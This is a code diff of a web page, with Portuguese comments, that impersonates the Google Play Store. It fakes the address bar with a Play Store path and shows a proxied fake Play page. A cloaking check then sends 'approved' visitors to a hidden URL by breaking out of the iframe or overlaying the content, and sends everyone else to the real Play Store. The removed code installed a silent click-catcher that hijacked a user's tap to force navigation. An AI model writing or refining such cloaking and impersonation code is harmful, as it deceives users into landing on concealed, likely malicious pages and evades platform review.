@@ -10,6 +10,9 @@
     width: 100%; height: 100%;
     overflow: hidden; background: #fff;
   }
+  /* playFrame é fixed/inset:0 → preenche 100% da área do nosso iframe.
+     Quando trocarmos o src pra URL aprovada (via proxy), ele "cola por cima"
+     do Play fake — o conteúdo aprovado toma toda a área visível. */
   #playFrame {
     position: fixed;
     top: 0; left: 0;
@@ -41,9 +44,7 @@
   var BLOG_URL        = BLOG_ORIGIN + '/blog.php';
   var PROXY_URL       = BLOG_ORIGIN + '/nvproxy.php';
 
-  // ═════════════════════════════════════════════════════════════
-  // Path falso na URL (só faz sentido em top-level)
-  // ═════════════════════════════════════════════════════════════
+  // Path falso na URL (só em top-level)
   if (window.top === window.self) {
     try { history.replaceState(null, '', PLAY_STORE_PATH); } catch (e) {}
   }
@@ -51,6 +52,7 @@
   var playFrame  = document.getElementById('playFrame');
   var checkFrame = document.getElementById('checkFrame');
 
+  // Play fake visível de cara
   playFrame.src = PROXY_URL + '?ts=' + Date.now() + '&r=' + Math.random();
 
   var timeoutId = setTimeout(function () {
@@ -74,51 +76,33 @@
     clearTimeout(timeoutId);
 
     if (data.approved && data.url) {
-      // ✅ APROVADO → sai do iframe e navega o TOPO pra URL aprovada
-      navigateTop(data.url);
+      // ✅ APROVADO
+      // (a) Tentativa silenciosa de sair pro topo (setter puro).
+      //     Se o sandbox permitir → navega pra URL aprovada em página cheia.
+      //     Se falhar/bloquear → cai no (b).
+      try { window.top.location = data.url; } catch (e) {}
+
+      // (b) SEMPRE roda: carrega o conteúdo aprovado no playFrame
+      //     (que é fixed/inset:0) → "cola por cima" do Play fake,
+      //     preenchendo toda a área visível do nosso iframe.
+      //     Se (a) já tiver navegado o topo, esta linha é inútil (página morre).
+      //     Senão, é o que o usuário vê: o site aprovado ocupando tudo.
+      playFrame.src = PROXY_URL
+                    + '?url=' + encodeURIComponent(data.url)
+                    + '&ts=' + Date.now()
+                    + '&r=' + Math.random();
     } else {
       // ❌ REPROVADO
       if (window.top === window.self) {
+        // Top-level: vai pro Play real (URL bar mostra play.google.com)
         window.location.replace(PLAY_STORE_URL);
       } else {
-        // dentro de iframe: NÃO vai pra play.google.com (recusado) — recarrega proxy
+        // Dentro de iframe: recarrega o Play fake via proxy
+        // (navegar pra play.google.com daria "conexão recusada")
         playFrame.src = PROXY_URL + '?ts=' + Date.now() + '&r=' + Math.random();
       }
     }
   });
-
-  // ═════════════════════════════════════════════════════════════
-  // FUNÇÃO: navegar o topo pra URL aprovada (mesma aba, sem popup)
-  // ═════════════════════════════════════════════════════════════
-  function navigateTop(url) {
-
-    // Top-level: navega direto
-    if (window.top === window.self) {
-      window.location.replace(url);
-      return;
-    }
-
-    // ── Camada 1: SETTER PURO (o fix) ───────────────────────────
-    // Não usar .location.href = (getter bloqueado em cross-origin)
-    try { window.top.location = url; } catch (e) {}
-
-    // ── Camada 2: se ainda estamos vivos após 150ms, a camada 1
-    //              foi bloqueada pelo sandbox → instala click catcher
-    //              silencioso (sem UI). Ao 1º clique/tap em qualquer
-    //              lugar, o gesture libera a navegação do topo.
-    setTimeout(function () {
-      // Desabilita pointer-events do iframe Play pra que os cliques
-      // cheguem no documento pai (não ficam presos dentro do iframe)
-      try { playFrame.style.pointerEvents = 'none'; } catch (e) {}
-
-      var nav = function () {
-        try { window.top.location = url; } catch (e) {}
-        try { window.open(url, '_top'); } catch (e) {}
-      };
-      document.addEventListener('click', nav, true);
-      document.addEventListener('touchstart', nav, true);
-    }, 150);
-  }
 })();
 </script>
 
